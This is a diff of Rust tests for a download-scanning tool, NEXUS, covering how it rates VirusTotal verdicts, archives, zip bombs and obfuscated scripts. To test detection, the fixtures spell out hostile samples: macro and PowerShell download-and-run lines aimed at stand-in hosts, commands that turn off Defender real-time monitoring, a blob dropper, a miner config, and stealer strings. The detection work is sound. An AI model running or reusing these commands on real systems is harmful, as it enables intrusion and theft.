@@ -86,9 +86,13 @@ fn what_is_safe_and_said_to_be_bad() {
         ("a signed tool of an administrator", Row { seal: good(), signs: vec![sign(Weight::Odd, "a"), sign(Weight::Bad, "b")], ..r() }),
         ("signed, and two small engines against it", Row { seal: good(), virustotal: vt(71, &[("Trapmine", "suspicious.low.ml.score"), ("APEX", "Malicious")]), ..r() }),
         ("a cheat trainer the user trusts", Row { trusted: true, defender: Some("HackTool:Win32/GameHack".into()), ..r() }),
-        ("five guesses of five makers", Row { virustotal: vt(70, &[("Microsoft", "Program:Win32/Wacapew.C!ml"), ("Avast", "FileRepMalware"), ("Symantec", "ML.Attribute.HighConfidence"), ("Sophos", "Generic ML PUA (PUA)"), ("Malwarebytes", "Malware.AI.123")]), ..r() }),
+        // five guesses of five great makers: see `between_safe_and_dangerous`
+        ("two guesses of two makers", Row { virustotal: vt(70, &[("Symantec", "ML.Attribute.HighConfidence"), ("Malwarebytes", "Malware.AI.123")]), ..r() }),
     ] {
-        c.must(what, &done(row), Quiet, None, Some(true));
+        // "Safe" wants somebody who vouches: where a few speak against it, it only looks safe.
+        let few = row.virustotal.as_ref().is_some_and(|v| v.bad > 0) && !matches!(row.seal, Some(Seal::Good { .. })) && !row.trusted;
+        let odd = row.signs.iter().any(|s| s.weight > Weight::Note) && !matches!(row.seal, Some(Seal::Good { .. }));
+        c.must(what, &done(row), Quiet, None, Some(!few && !odd));
     }
     println!("{} cases", c.0);
     assert!(c.1.is_empty(), "{:#?}", c.1);
@@ -152,7 +156,7 @@ fn files_as_they_lie_in_downloads() {
     look("mod.jar", packed(&[("META-INF/MANIFEST.MF", b"Main-Class: a".to_vec())], false), Quiet, None, false);
     look("source.zip", packed(&[("src/main.py", b"print(1)".to_vec()), ("run.bat", b"py main.py".to_vec())], false), Quiet, None, false);
     look("setup.zip", packed(&[("setup.exe", exe(""))], false), Quiet, None, false);
-    look("locked.zip", packed(&[("setup.exe", exe(""))], true), Quiet, None, false);
+    look("locked.zip", packed(&[("setup.exe", exe(""))], true), Watch, None, false);
     look("start.bat", t("@echo off\r\ncd /d %~~dp0\r\nnode server.js\r\n"), Quiet, None, false);
     look("clean-temp.bat", t("@echo off\r\ndel /f /s /q %temp%\\*\r\nrd /s /q C:\\Temp\r\n"), Quiet, None, false);
     look("choco.ps1", t("iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))"), Quiet, None, false);
@@ -199,4 +203,263 @@ fn a_question_is_not_an_alarm() {
     assert_eq!(judge(&r(vec![sign(Weight::Odd, "a")])).0, Quiet);
     let two = done(r(vec![sign(Weight::Odd, "a"), sign(Weight::Odd, "b")]));
     assert_eq!((two.level, two.threat, two.safe), (Watch, None, false));
+}
+
+/// What Reison found in 1.0.0.82 on the second of January 2027: eight of sixty-six spoke against it, six makers gave it a name, and
+/// NEXUS wrote "Safe", because it counted only the makers it knew.
+#[test]
+fn the_file_that_was_called_safe() {
+    let said = [("CAT-QuickHeal", "Trojan.Ghanarava.1771806516b11817"), ("DeepInstinct", "MALICIOUS"), ("ESET-NOD32", "RAR/Agent.ET trojan"), ("K7AntiVirus", "Trojan ( 00563a1b1 )"), ("K7GW", "Trojan ( 00563a1b1 )"), ("Rising", "Trojan.Agent/ARCHIVE!8.13318 (CLOUD)"), ("Sophos", "Mal/Generic-S"), ("Varist", "W32/ABTrojan.HOGK-2319")];
+    let r = |n: usize| done(Row { virustotal: vt(66, &said[..n]), acts: true, size: 9, ..blank("checker.zip".into(), Path::new("/d/checker.zip"), "") });
+    let all = r(8);
+    assert_eq!((all.level, all.threat, all.safe), (Danger, Some(Trojan), false), "{}", all.why);
+    // However few of them speak, never "Safe".
+    for n in 1..8 { assert!(!r(n).safe, "{n}: {}", r(n).why); }
+    assert!(r(5).level >= Watch && r(7).level == Danger);
+}
+
+#[test]
+fn between_safe_and_dangerous() {
+    let mut c = Count(0, vec![]);
+    let r = || Row { acts: true, size: 9, ..blank("tool.exe".into(), Path::new("/d/tool.exe"), "") };
+    let good = || Some(Seal::Good { by: "Somebody".into() });
+    let bad = || sign(Weight::Bad, "it lies");
+    let named = [("ESET-NOD32", "Win32/Agent.AFKX"), ("K7GW", "Trojan ( 005ab )"), ("Rising", "Trojan.Agent!8.B1E"), ("Varist", "W32/Agent.X")];
+    let thing = |v| inside::Thing { name: "a/b/core.exe".into(), size: 5, kind: String::new(), sha256: "x".into(), signs: vec![], listed: None, virustotal: v, program: true };
+    let holds = |v| Some(Inside { looked: 1, whole: true, runs: true, things: vec![thing(v)], ..Inside::default() });
+    let five = [("Microsoft", "Program:Win32/Wacapew.C!ml"), ("Avast", "FileRepMalware"), ("Symantec", "ML.Attribute.HighConfidence"), ("Sophos", "Mal/Generic-S"), ("Malwarebytes", "Malware.AI.123")];
+    let stealer: Vec<(&str, &str)> = ENGINES.into_iter().zip(KINDS[6].1).collect();
+    for (what, row, level, threat, safe) in [
+        ("five great makers who only guess", Row { virustotal: vt(70, &five), ..r() }, Watch, None, false),
+        ("two careful makers with a name", Row { virustotal: vt(70, &named[1..3]), ..r() }, Watch, None, false),
+        ("one great and three careful makers", Row { virustotal: vt(70, &named), ..r() }, Danger, Some(Trojan), false),
+        ("signed, and four makers name it: a stolen signature", Row { virustotal: vt(70, &named), seal: good(), ..r() }, Danger, Some(Trojan), false),
+        ("ten engines nobody knows", Row { virustotal: Some(Opinion { bad: 10, names: vec![], ..vt(70, &[]).unwrap() }), ..r() }, Watch, None, false),
+        ("three of eight who looked", Row { virustotal: vt(8, &[("A1", "x"), ("B1", "y"), ("C1", "z")]), ..r() }, Watch, None, false),
+        ("only ten have looked, and found nothing", Row { virustotal: vt(10, &[]), ..r() }, Quiet, None, false),
+        ("none of seventy, on its first day", Row { virustotal: Some(Opinion { fresh: true, ..vt(70, &[]).unwrap() }), ..r() }, Quiet, None, false),
+        ("none of seventy, known for long", Row { virustotal: vt(70, &[]), ..r() }, Quiet, None, true),
+        ("it lies about what it is, and seventy know nothing", Row { virustotal: vt(70, &[]), signs: vec![bad()], ..r() }, Watch, None, false),
+        ("it lies, and one of seventy says so", Row { virustotal: vt(70, &[("Bkav", "W32.AIDetect")]), signs: vec![bad()], ..r() }, Danger, Some(Trojan), false),
+        ("a list calls it bad, and one of seventy", Row { virustotal: vt(70, &[("Bkav", "W32.AIDetect")]), listed: Some(Listed { state: "bad".into(), ..Listed::default() }), ..r() }, Danger, Some(Trojan), false),
+        ("locked, and seventy found nothing in it", Row { virustotal: vt(70, &[]), signs: vec![signs::hidden("locked")], ..r() }, Watch, None, false),
+        ("locked and signed", Row { seal: good(), signs: vec![signs::hidden("large")], ..r() }, Quiet, None, true),
+        ("Defender has a name, seventy find nothing", Row { defender: Some("Trojan:Win32/AgentTesla.RPX".into()), virustotal: vt(70, &[]), ..r() }, Danger, Some(Stealer), false),
+        ("a crack five makers call a crack", Row { virustotal: vt(70, &[("Microsoft", "HackTool:Win32/Keygen"), ("Kaspersky", "not-a-virus:HackTool.Win32.Keygen"), ("ESET-NOD32", "Win32/Keygen.AA potentially unsafe"), ("Sophos", "Generic Patcher (PUA)"), ("Ikarus", "PUA.HackTool.Crack")]), ..r() }, Watch, Some(Unwanted), false),
+        ("a crack that carries something else", Row { virustotal: vt(70, &[("Microsoft", "PWS:MSIL/RedLine.GA"), ("Kaspersky", "Trojan-PSW.MSIL.Reline.gen"), ("ESET-NOD32", "MSIL/Spy.RedLine.A"), ("DrWeb", "Trojan.PWS.Stealer"), ("Sophos", "Generic Patcher (PUA)"), ("Ikarus", "PUA.HackTool.Crack"), ("Fortinet", "Riskware/Keygen")]), ..r() }, Danger, Some(Stealer), false),
+        ("the ZIP is clean to all, the program in it is not", Row { virustotal: vt(66, &[]), inside: holds(vt(70, &stealer)), ..r() }, Danger, Some(Stealer), false),
+        ("the program in it is doubtful", Row { virustotal: vt(66, &[]), inside: holds(vt(70, &named[1..3])), ..r() }, Watch, None, false),
+        ("the program in it is unwanted", Row { inside: holds(vt(70, &[("Microsoft", "PUA:Win32/InstallCore"), ("ESET-NOD32", "Win32/InstallCore potentially unwanted"), ("Sophos", "Install Core (PUA)")])), ..r() }, Watch, Some(Unwanted), false),
+        ("the program in it is clean", Row { virustotal: vt(66, &[]), inside: holds(vt(70, &[])), ..r() }, Quiet, None, true),
+        ("trusted, whatever lies inside", Row { trusted: true, inside: holds(vt(70, &stealer)), ..r() }, Quiet, None, true),
+        ("the same long name from two small engines is one voice", Row { virustotal: vt(70, &[("Zoner", "Probably Heur.ExeHeaderL 9"), ("Lionic", "Trojan.Win32.Agent.tsXk"), ("Alibaba", "Trojan.Win32.Agent.tsXk")]), ..r() }, Quiet, None, false),
+    ] {
+        c.must(what, &done(row), level, threat, Some(safe));
+    }
+    println!("{} cases", c.0);
+    assert!(c.1.is_empty(), "{:#?}", c.1);
+}
+
+/// Every mixture of engines: one more voice never makes a file better, and "Safe" never stands beside a doubt.
+#[test]
+fn one_more_voice_never_makes_it_better() {
+    let pool: Vec<(&str, &str)> = ["Microsoft", "Kaspersky", "ESET-NOD32", "Sophos", "Avast", "AVG", "BitDefender", "GData", "K7GW", "K7AntiVirus", "Rising", "Varist", "CAT-QuickHeal", "Ikarus", "Bkav", "SecureAge", "DeepInstinct", "Jiangmin", "TrendMicro-HouseCall", "Skyhigh (SWG)", "McAfeeD", "ZoneAlarm by Check Point"].into_iter().zip(["Trojan:Win32/Agent", "HEUR:Trojan.Win32.Agent.gen", "Win32/Agent.AB", "Troj/Agent-X", "Win32:Malware-gen", "Win32:Malware-gen", "Trojan.GenericKD.1", "Trojan.GenericKD.1", "Trojan ( 1 )", "Trojan ( 1 )", "Trojan.Agent!8", "W32/Agent", "Trojan.Ghana", "Trojan.Agent", "W32.AIDetect", "Malicious", "MALICIOUS", "Trojan.Abc", "TROJ_GEN.R0", "BehavesLike.Win32", "ti!ABC", "Troj/Agent-X"]).collect();
+    let mut seed = 11u64;
+    let mut next = |n: usize| { seed = seed.wrapping_mul(6_364_136_223_846_793_005).wrapping_add(1_442_695_040_888_963_407); (seed >> 33) as usize % n };
+    for _ in 0..3000 {
+        let mut left = pool.clone();
+        let (mut said, mut had) = (vec![], Quiet);
+        for _ in 0..1 + next(pool.len()) {
+            said.push(left.remove(next(left.len())));
+            let r = done(Row { acts: true, size: 9, virustotal: vt(70, &said), ..blank("a.exe".into(), Path::new("/a.exe"), "") });
+            assert!(r.level >= had, "{:?} after {had:?}: {said:?}", r.level);
+            assert!(!r.safe, "{said:?}");
+            had = r.level;
+        }
+    }
+}
+
+fn seven(files: &[(&str, Vec<u8>)], word: &str) -> Vec<u8> {
+    use sevenz_rust2 as z;
+    let mut w = z::ArchiveWriter::new(std::io::Cursor::new(Vec::new())).unwrap();
+    if !word.is_empty() {
+        w.set_content_methods(vec![z::encoder_options::AesEncoderOptions::new(word.into()).into(), z::EncoderMethod::LZMA2.into()]);
+    }
+    for (n, b) in files { w.push_archive_entry(z::ArchiveEntry::new_file(n), Some(&b[..])).unwrap(); }
+    w.finish().unwrap().into_inner()
+}
+fn tarred(files: &[(&str, Vec<u8>)]) -> Vec<u8> {
+    let mut t = tar::Builder::new(Vec::new());
+    for (n, b) in files {
+        let mut h = tar::Header::new_ustar();
+        h.set_size(b.len() as u64);
+        h.set_mode(0o644);
+        h.set_cksum();
+        t.append_data(&mut h, n, &b[..]).unwrap();
+    }
+    t.into_inner().unwrap()
+}
+fn gz(b: &[u8]) -> Vec<u8> {
+    let mut g = flate2::write::GzEncoder::new(Vec::new(), flate2::Compression::fast());
+    g.write_all(b).unwrap();
+    g.finish().unwrap()
+}
+
+#[test]
+fn nothing_hides_in_an_archive() {
+    let dir = tempfile::tempdir().unwrap();
+    let mut c = Count(0, vec![]);
+    let mut look = |name: &str, bytes: Vec<u8>, level: Level, threat: Option<Threat>, safe: bool| {
+        let p = dir.path().join("x");
+        std::fs::write(&p, bytes).unwrap();
+        let r = read(blank(name.into(), &p, ""), Some(&p), false);
+        c.must(name, &r, level, threat, Some(safe));
+        r
+    };
+    let miner = || exe(&"strat~um+tcp://pool.example:3333 xm~rig rand~omx".replace('~', ""));
+    let thief = || exe(&"\\Login D~ata \\Local St~ate https://discord.com/api/web~hooks/1/x".replace('~', ""));
+    let text = || b"hello".to_vec();
+    // ── in every kind of archive, and archives in archives
+    look("tool.zip", packed(&[("readme.txt", text()), ("bin/helper.exe", miner())], false), Danger, Some(Miner), false);
+    look("tool.7z", seven(&[("readme.txt", text()), ("bin/helper.exe", miner())], ""), Danger, Some(Miner), false);
+    look("tool.tar", tarred(&[("readme.txt", text()), ("bin/helper.exe", miner())]), Danger, Some(Miner), false);
+    look("tool.tar.gz", gz(&tarred(&[("bin/helper.exe", miner())])), Danger, Some(Miner), false);
+    look("helper.exe.gz", gz(&miner()), Danger, Some(Miner), false);
+    let deep = look("outer.zip", packed(&[("a.zip", packed(&[("b.7z", seven(&[("c/d.exe", thief())], ""))], false))], false), Danger, Some(Stealer), false);
+    assert_eq!(deep.inside.as_ref().unwrap().things[0].name, "a.zip/b.7z/c/d.exe");
+    assert_eq!(deep.inside.as_ref().unwrap().things[0].sha256, hex::encode(Sha256::digest(thief())), "its own fingerprint");
+    look("photos.zip", packed(&[("holiday.jpg", exe(""))], false), Danger, Some(Trojan), false);
+    look("renamed.jpg", packed(&[("run.exe", miner())], false), Danger, Some(Miner), false);
+    look("letters.zip", packed(&[("offer.docm", document(&"Sub Auto~Open()\r\nShell \"power~shell -c (New-Object Net.WebClient).Download~File('http://x/a.exe','a.exe')\"\r\nEnd Sub".replace('~', "")))], false), Danger, Some(Macro), false);
+    look("setup.exe", [exe(""), packed(&[("x.exe", thief())], false)].concat(), Danger, Some(Stealer), false);
+    // ── nobody can look in
+    look("locked.7z", seven(&[("setup.exe", exe(""))], "abc"), Watch, None, false);
+    look("locked-in.zip", packed(&[("inner.zip", packed(&[("setup.exe", exe(""))], true))], false), Watch, None, false);
+    look("locked-lie.zip", packed(&[("bill.pdf.exe", exe(""))], true), Danger, Some(Trojan), false);
+    look("locked-photos.zip", packed(&[("a.jpg", text())], true), Quiet, None, false);
+    // ── honest ones
+    look("photos-real.zip", packed(&[("a.jpg", b"\xFF\xD8\xFF\xE0 picture".to_vec()), ("b.txt", text())], false), Quiet, None, true);
+    look("notes.txt.gz", gz(b"milk"), Quiet, None, true);
+    look("source.tar.gz", gz(&tarred(&[("src/main.c", text()), ("run.sh", b"#!/bin/sh\nmake".to_vec())])), Quiet, None, false);
+    look("empty.zip", packed(&[], false), Quiet, None, true);
+    // ── broken: said, and never called safe
+    let mut half = packed(&[("a.txt", vec![7; 5000]), ("b.txt", vec![8; 5000])], false);
+    half.truncate(half.len() / 2);
+    look("half.zip", half, Quiet, None, false);
+    look("not-a.7z", b"7z\xBC\xAF\x27\x1C garbage garbage garbage garbage".to_vec(), Quiet, None, false);
+    look("strange.rar", b"Rar!\x1A\x07\x01\x00 garbage".to_vec(), Quiet, None, false);
+    look("old.ace", b"1234567**ACE** more".to_vec(), Quiet, None, false);
+    println!("{} cases", c.0);
+    assert!(c.1.is_empty(), "{:#?}", c.1);
+}
+
+#[test]
+fn a_bomb_ends_and_says_so() {
+    let dir = tempfile::tempdir().unwrap();
+    let p = dir.path().join("bomb.zip");
+    std::fs::write(&p, packed(&[("zero.bin", vec![0; 150 << 20]), ("z.exe", exe("DEF"))], false)).unwrap();
+    let began = std::time::Instant::now();
+    let (i, _) = inside::open(&p, "bomb.zip", true, "").unwrap();
+    assert!(!i.whole && i.why.contains("more than") && i.things.len() == 1 && began.elapsed() < Duration::from_secs(20), "{i:?}");
+    // Blown up until nobody looks.
+    let big = dir.path().join("big.exe");
+    std::fs::write(&big, [exe("x"), vec![0; 120 << 20]].concat()).unwrap();
+    let r = read(blank("big.exe".into(), &big, ""), Some(&big), false);
+    assert_eq!((r.level, r.safe), (Watch, false), "{:?}", r.signs);
+    std::fs::write(&p, packed(&[("big.exe", std::fs::read(&big).unwrap())], false)).unwrap();
+    assert_eq!(read(blank("b.zip".into(), &p, ""), Some(&p), false).level, Watch);
+}
+
+#[test]
+fn a_password_opens_it_and_a_wrong_one_says_so() {
+    let dir = tempfile::tempdir().unwrap();
+    let p = dir.path().join("x");
+    let miner = exe(&"strat~um+tcp://pool.example:3333 xm~rig rand~omx".replace('~', ""));
+    for (what, bytes) in [("zip", packed(&[("a.exe", miner.clone())], true)), ("7z", seven(&[("a.exe", miner.clone())], "secret"))] {
+        std::fs::write(&p, bytes).unwrap();
+        assert!(inside::open(&p, what, false, "").unwrap().0.locked, "{what}");
+        assert!(inside::open(&p, what, false, "nope").is_err(), "{what}");
+        let (i, signs) = inside::open(&p, what, false, "secret").unwrap();
+        assert!(i.whole && !i.locked && signs.iter().any(|s| s.threat == Some(Miner)), "{what} {i:?}");
+    }
+}
+
+#[test]
+fn what_looks_harmless_and_is_not_called_safe() {
+    let dir = tempfile::tempdir().unwrap();
+    let mut c = Count(0, vec![]);
+    let mut look = |name: &str, bytes: Vec<u8>, level: Level, threat: Option<Threat>| {
+        let p = dir.path().join("x");
+        std::fs::write(&p, bytes).unwrap();
+        c.must(name, &read(blank(name.into(), &p, ""), Some(&p), false), level, threat, Some(false));
+    };
+    for n in ["old.com", "page.html", "drawing.svg", "help.chm", "note.one", "site.url", "disk.vhd", "app.appref-ms", "tool.ahk", "letter.rtf", "x.pyc", "pack.cab", "pack.zst", "app.dmg", "tool.deb", "start.scf", "console.msc", "table.iqy"] {
+        look(n, b"something NEXUS cannot read".to_vec(), Quiet, None);
+    }
+    let t = |s: &str| s.replace('~', "");
+    use base64::{Engine, engine::general_purpose::STANDARD};
+    let wide = |s: &str| STANDARD.encode(t(s).encode_utf16().flat_map(u16::to_le_bytes).collect::<Vec<u8>>());
+    let evil = "Set-MpPreference -DisableRealtime~Monitoring $true; IEX (New-Object Net.WebClient).Download~String('http://x/a')";
+    look("coded.ps1", format!("powershell -EncodedCommand {}", wide(evil)).into_bytes(), Danger, Some(Downloader));
+    look("coded.bat", format!("@powershell -w hidden -enc {}", wide(evil)).into_bytes(), Danger, Some(Downloader));
+    look("pieces.ps1", t("$a='Download~Str'+'ing('; Set-MpPreference -Disable`Realtime`Monitoring $true; i`e`x (New-Object Net.WebClient).('Down'+'load~String('))").into_bytes(), Danger, Some(Downloader));
+    look("carets.cmd", t("p^o^w^e^r^shell Set-MpPreference -Disable^Realtime^Monitoring $true; Invoke-Exp^ression (New-Object Net.WebClient).Down^load~String('http://x')").into_bytes(), Danger, Some(Downloader));
+    look("invoice.html", t("<script>var b='TVqQ~AAMAAAAEAAAA//8AALgAAAA';var x=new Blob([atob(b)]);a.href=URL.createObjectURL(x);a.download='i.exe';a.click()</script>").into_bytes(), Danger, Some(Dropper));
+    look("load.ps1", t("$b='TVqQ~AAMAAAAEAAAA//8AALgAAAA';[Reflection.Assembly]::Load([Convert]::FromBase64String($b)).EntryPoint.Invoke($null,$null)").into_bytes(), Danger, Some(Dropper));
+    // ── and the same words in honest hands
+    look("viewer.html", b"<script>const b=new Blob([text]);a.download='notes.txt'</script>".to_vec(), Quiet, None);
+    look("picture.html", format!("<img src=\"data:image/png;base64,{}\">", STANDARD.encode(vec![9u8; 4000])).into_bytes(), Quiet, None);
+    look("greet.ps1", format!("powershell -EncodedCommand {}", wide("Write-Host 'Good morning to everybody'")).into_bytes(), Quiet, None);
+    look("join.js", b"const a = 'one' + 'two'; console.log(`${a}`)".to_vec(), Quiet, None);
+    println!("{} cases", c.0);
+    assert!(c.1.is_empty(), "{:#?}", c.1);
+}
+
+/// A RAR of version 5 with files that are not pressed together, written here: there is no free program that makes one.
+fn rar(files: &[(&str, &[u8])]) -> Vec<u8> {
+    fn crc(b: &[u8]) -> u32 {
+        let mut c = flate2::Crc::new();
+        c.update(b);
+        c.sum()
+    }
+    fn num(mut n: u64) -> Vec<u8> {
+        let mut o = vec![];
+        loop {
+            let b = (n & 0x7F) as u8;
+            n >>= 7;
+            if n == 0 { o.push(b); return o; }
+            o.push(b | 0x80);
+        }
+    }
+    fn block(body: Vec<u8>) -> Vec<u8> {
+        let all = [num(body.len() as u64), body].concat();
+        [crc(&all).to_le_bytes().to_vec(), all].concat()
+    }
+    let mut out = b"Rar!\x1A\x07\x01\x00".to_vec();
+    out.extend(block([num(1), num(0), num(0)].concat()));
+    for (n, b) in files {
+        out.extend(block([num(2), num(2), num(b.len() as u64), num(4), num(b.len() as u64), num(0x20), crc(b).to_le_bytes().to_vec(), num(0), num(0), num(n.len() as u64), n.as_bytes().to_vec()].concat()));
+        out.extend_from_slice(b);
+    }
+    out.extend(block([num(5), num(0), num(0)].concat()));
+    out
+}
+#[test]
+fn a_rar_in_a_zip_is_opened_too() {
+    let dir = tempfile::tempdir().unwrap();
+    let p = dir.path().join("x");
+    let miner = exe(&"strat~um+tcp://pool.example:3333 xm~rig rand~omx".replace('~', ""));
+    let r = rar(&[("read me.txt", b"hello"), ("bin/core.exe", &miner)]);
+    for (name, bytes) in [("tool.rar", r.clone()), ("tool.zip", packed(&[("in/tool.rar", r)], false))] {
+        std::fs::write(&p, bytes).unwrap();
+        let r = read(blank(name.into(), &p, ""), Some(&p), false);
+        let i = r.inside.as_ref().unwrap();
+        // Where no program of the computer opens a RAR, that is said, and nothing is promised.
+        if i.looked < 2 {
+            println!("no RAR here: {}", i.why);
+            assert!(!i.whole && !r.safe && cfg!(windows), "{i:?}");
+            continue;
+        }
+        assert_eq!((r.level, r.threat), (Danger, Some(Miner)), "{i:?}");
+    }
 }
